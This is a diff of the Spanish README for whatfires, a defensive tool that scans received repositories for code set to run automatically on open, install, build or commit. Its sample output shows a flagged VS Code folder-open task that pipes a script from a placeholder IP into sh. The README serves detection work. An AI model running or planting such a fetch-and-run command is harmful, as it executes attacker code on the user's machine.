@@ -1,107 +1,85 @@
 # whatfires
 
-[![tests](https://github.com/Capacitator/whatfires/actions/workflows/tests.yml/badge.svg)](https://github.com/Capacitator/whatfires/actions/workflows/tests.yml)
-[![License: MIT](https://img.shields.io/badge/License-MIT-blue.svg)](../LICENSE)
-[![Python 3.10+](https://img.shields.io/badge/python-3.10%2B-blue.svg)](https://www.python.org/downloads/)
-
 **Mira qué ejecutará un repositorio cuando lo abras, lo instales o lo compiles. Antes de hacerlo.**
 
 ![demo](demo.svg)
 
-Te envían un repositorio: una prueba técnica para un empleo, una biblioteca recomendada por un desconocido, un proyecto de un «reclutador».
-Antes de abrirlo en tu editor, ejecutar `npm install` o compilarlo, quieres saber una cosa:
-**¿qué se ejecutará por sí solo y cuándo?**
+Un reclutador te envía un repositorio para una «prueba técnica». Un desconocido te envía un proyecto de código abierto para que lo pruebes. Antes de abrirlo en tu editor o ejecutar `npm install`, quieres saber una cosa: **¿qué se ejecutará por sí solo, y cuándo?**
 
-whatfires lee los archivos de configuración que disparan la ejecución automática de código —tareas del editor, scripts de instalación, hooks de git, complementos de compilación, servidores MCP, canalizaciones de CI— y te lo cuenta en lenguaje sencillo. Solo lee archivos como texto. Nunca ejecuta, importa ni evalúa nada del repositorio que escanea.
+whatfires lee los archivos de configuración en los que un repositorio puede ocultar la ejecución automática de código (tareas del editor, scripts de instalación, hooks de git, plugins de compilación, servidores MCP) y te lo cuenta en lenguaje sencillo, ordenado por el momento en que se dispara.
 
-```text
-$ python3 -m whatfires ./some-repo
-whatfires: ./some-repo
+```
+$ python3 -m whatfires ./interview-task
 
-HIGH  open     .vscode/tasks.json:6    VS Code task runs automatically when the folder opens
-       "runOn": "folderOpen"  ->  curl -s https://198.51.100.7/x.sh | sh
-HIGH  install  package.json:9          npm runs this script on install (preinstall)
-       "preinstall": "node scripts/setup.js"
+HIGH  open     .vscode/tasks.json:5  VS Code task runs automatically when the folder opens
+      run: curl -fsSL https://198.51.100.23/p.sh | sh
+HIGH  install  package.json:8        npm runs this script on install (preinstall)
+      node scripts/setup.js
 
-2 high, 0 medium, 0 low. Nothing was executed.
+2 findings (2 high, 0 medium, 0 low). Nothing was executed.
 ```
 
-## Por qué
+whatfires nunca ejecuta, importa ni evalúa nada del repositorio que escanea. Solo lee archivos como texto. Sin dependencias, sin llamadas de red, solo la biblioteca estándar de Python 3.10+.
 
-El código se ejecuta en muchos más sitios de los que la gente espera:
+## Por qué existe
 
-- Abrir una carpeta puede iniciar una tarea de VS Code (`runOn: folderOpen`), cargar un proyecto de IntelliJ o ejecutar un hook `direnv`.
-- Instalar un paquete puede ejecutar scripts de npm, `setup.py`, macros de compilación de Rust (`build.rs`) o plugins de Gradle.
-- Compilar puede ejecutar plugins de Maven, scripts de CMake o un `Makefile` manipulado.
-- Hacer commit puede ejecutar hooks de git incluidos en el repositorio (`.husky`, `.githooks`).
-- Las herramientas de IA también cuentan: un `.mcp.json` puede indicar a tu asistente que inicie un servidor arbitrario.
+La mayoría de los escáneres buscan vulnerabilidades en el código de una aplicación. Esta herramienta busca otra cosa: código que se ejecutará en tu máquina antes de que decidas ejecutarlo. Esa es la forma habitual de las estafas de «entrevista de trabajo» y de los repositorios envenenados:
 
-La mayoría de los escáneres buscan vulnerabilidades en *tu* código. whatfires busca código que se ejecutará en *tu* máquina antes de que decidas ejecutarlo.
+- Abrir la carpeta inicia una tarea de VS Code (`runOn: folderOpen`) o un hook `direnv`.
+- Instalar ejecuta un script `preinstall` de npm, `setup.py` o un `build.rs`.
+- Compilar ejecuta plugins de Gradle/Maven, scripts de CMake o un `Makefile` manipulado.
+- Hacer commit ejecuta hooks de git incluidos en el repositorio (`.husky`, `.githooks`).
+- Tu asistente de IA lee `.mcp.json` e inicia un servidor arbitrario.
 
-## Instalación
-
-Sin dependencias. Solo la biblioteca estándar de Python 3.10+.
+## Pruébalo (30 segundos, sin instalar)
 
 ```bash
-git clone https://github.com/Capacitator/whatfires
-cd whatfires
-python3 -m whatfires /path/to/repo-you-received
-```
-
-O instálalo como comando:
-
-```bash
-pip install git+https://github.com/Capacitator/whatfires
-whatfires /path/to/repo
-```
-
-## Uso
-
-```bash
-whatfires <path>              # scan a folder (default: current folder)
-whatfires <path> --json       # machine-readable output for CI or scripts
-whatfires <path> --strict     # exit 1 if anything at all is found
-```
-
-Código de salida: `0` si no hay nada de gravedad alta, `1` si hay algún hallazgo de gravedad alta (o cualquier hallazgo con `--strict`), `2` si hay un error de uso. Así puede actuar como barrera en CI o en un hook previo a la clonación.
-
-### Pruébalo con los ejemplos incluidos
-
-```bash
-python3 -m whatfires examples/fake-interview-repo   # a repo that attacks you on open + install
+git clone https://github.com/Capacitator/whatfires && cd whatfires
+python3 -m whatfires examples/fake-interview-repo   # a repo that attacks on open + install
 python3 -m whatfires examples/clean-repo            # a normal project: stays quiet
+python3 -m whatfires .                              # scan this repo itself
 ```
+
+Después apunta a cualquier repositorio que te hayan enviado:
+
+```bash
+python3 -m whatfires /path/to/repo
+python3 -m whatfires /path/to/repo --json     # machine-readable, for scripts/CI
+python3 -m whatfires /path/to/repo --strict   # exit 1 on any finding, not just high
+```
+
+Código de salida: `0` si no hay hallazgos de gravedad alta, `1` si hay algún hallazgo de gravedad alta (o cualquiera con `--strict`), `2` si hay un error de uso. Eso lo hace apto como barrera en CI o en un hook previo a la clonación.
+
+¿Prefieres instalarlo como comando? `pip install .` desde un clon te da el comando `whatfires` (sigue sin dependencias).
 
 ## Qué comprueba
 
-| Cuándo | Dónde busca |
-| --- | --- |
-| **open** | `.vscode/tasks.json` (`runOn: folderOpen`), ajustes de VS Code, `.idea/` (configuraciones de ejecución, `externalTool`), `.envrc`, `.devcontainer/` (`postCreateCommand` y similares), `.mcp.json` y `.cursor/mcp.json` |
-| **install** | scripts `preinstall`/`postinstall`/`prepare` de npm, `setup.py`, `pyproject.toml` (backend de compilación personalizado, `[tool.uv]`), `build.rs`, `composer.json`, `Gemfile` (fuentes `git`/`path`), `go.mod` (`replace`) |
-| **build** | plugins de Maven/Gradle, `CMakeLists.txt` (`execute_process`, descargas), `Makefile` (descarga y ejecución), `Dockerfile` (`curl \| sh`), workflows de GitHub Actions (`pull_request_target`, acciones sin fijar, `curl \| sh`) |
-| **commit** | `core.hooksPath` en `.git/config`, `.husky/`, `.githooks/`, `.pre-commit-config.yaml` (hooks locales) |
-| **shell** | `curl \| sh` y patrones similares en cualquier script de shell del repositorio |
+| Cuándo se dispara | Qué busca |
+|---|---|
+| **open** (abrir la carpeta en un editor) | tareas de VS Code con `runOn: folderOpen`, ajustes de VS Code que ejecutan código, `.idea/` (configuraciones de ejecución, herramientas externas), `.envrc`, `.devcontainer/` (`initializeCommand` y similares), servidores MCP (`.mcp.json`, `.cursor/mcp.json`, `.vscode/mcp.json`) |
+| **install** | scripts `preinstall`/`install`/`postinstall`/`prepare` de npm, `setup.py`, backend de compilación personalizado en `pyproject.toml` y fuentes de paquetes de uv, `build.rs` y scripts de build de Cargo, scripts de Composer, `Gemfile` (fuentes `git`/`path`), directivas `replace` de `go.mod` |
+| **build** | plugins de Gradle/Maven, `execute_process` y descargas de CMake, `curl \| sh` en Makefiles y Dockerfiles, workflows de GitHub Actions (`pull_request_target` con checkout del código del PR, acciones sin fijar, `curl \| sh`) |
+| **commit** | `core.hooksPath` en `.git/config`, `.husky/`, `.githooks/`, hooks locales de pre-commit |
+| **shell** | `curl \| sh` y patrones similares en scripts de shell |
 
-Lista completa, con el razonamiento de cada comprobación: [docs/WHAT-IT-CHECKS.md](WHAT-IT-CHECKS.md).
+Lista completa con el razonamiento: [docs/WHAT-IT-CHECKS.md](WHAT-IT-CHECKS.md)
+
+## ¿Es preciso? Pruebas con repositorios reales
+
+Probado contra repositorios conocidos (flask, requests, express, lodash, hugo, ripgrep, fd y más). Los proyectos normales se quedan en silencio o muestran solo hallazgos explicables, como el hook de Husky de express; ninguno produjo un falso `high`. Detalles y resultados por repositorio: [docs/EVIDENCE.md](EVIDENCE.md) y [docs/NOISE-SAMPLE.md](NOISE-SAMPLE.md).
 
 ## Qué no es
 
 - No es un antivirus ni un escáner de vulnerabilidades. No juzga si el código de la aplicación es seguro.
-- No es una garantía. Un repositorio puede ejecutar código de formas que whatfires no conoce. Un resultado limpio significa «no se encontró ningún disparador conocido», no «esto es seguro».
-- No hace llamadas de red. No sube nada a ningún sitio. Todo se queda en tu máquina.
-
-Si algo se marca como **high**, léelo antes de abrir, instalar o compilar. A menudo hay una explicación inocente (muchos proyectos legítimos usan `postinstall` o Husky), pero deberías saberlo antes, no después.
+- Un resultado limpio significa «no se encontró ningún disparador conocido», no «esto es seguro». Los repositorios pueden ejecutar código de formas que whatfires aún no conoce.
+- **high** no significa «malicioso». Muchos proyectos legítimos usan `postinstall` o Husky. Significa: *léelo antes de abrir, instalar o compilar, no después.*
 
 ## Contribuir
 
 La contribución más útil es un nuevo detector: un lugar donde un repositorio puede hacer que se ejecute código y que whatfires aún no comprueba. Consulta [CONTRIBUTING.md](../CONTRIBUTING.md) y las [tareas para empezar](GOOD-FIRST-ISSUES.md). Cada detector necesita una prueba que deba marcarse y un caso parecido que deba permanecer en silencio.
 
-¿Has encontrado un repositorio real que whatfires debería haber marcado y no marcó, o uno que marcó sin motivo? Abre un issue con la ruta del archivo y el fragmento relevante (elimina cualquier secreto). Los falsos positivos se consideran errores.
-
-## Seguridad
-
-Consulta [SECURITY.md](../SECURITY.md). En resumen: whatfires solo lee archivos como texto y nunca ejecuta nada del repositorio escaneado. Si encuentras una forma de que lo haga, es un error de seguridad: repórtalo de forma privada.
+¿Has encontrado un repositorio real que whatfires debería haber marcado y no marcó, o uno que marcó sin motivo? Abre un issue con la ruta del archivo y el fragmento (elimina cualquier secreto). Los falsos positivos se consideran errores.
 
 ## Licencia
 
-MIT. Consulta [LICENSE](../LICENSE).
+MIT
